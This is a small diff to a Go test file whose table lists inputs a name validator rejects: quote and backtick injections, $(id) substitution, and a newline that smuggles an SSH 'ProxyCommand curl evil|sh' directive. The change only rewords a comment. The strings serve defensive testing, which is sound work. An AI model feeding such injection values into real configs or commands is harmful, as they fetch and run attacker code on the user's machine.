@@ -45,8 +45,9 @@ func TestValidate_Rejects(t *testing.T) {
 		{"closing quote", "x'; rm"},
 		{"backticks", "x`whoami`"},
 		{"command substitution", "x$(id)"},
-		// The generated SSH config is Include-d by ~/.ssh/config: a newline
-		// adds directives such as ProxyCommand, a space adds host patterns.
+		// The generated SSH config is read by ssh, and may be Include-d by
+		// ~/.ssh/config: a newline adds directives such as ProxyCommand, a
+		// space adds host patterns.
 		{"newline", "x\n    ProxyCommand curl evil|sh"},
 		{"space", "with space"},
 		// The name must be a DNS label for the MagicDNS hostname and a valid
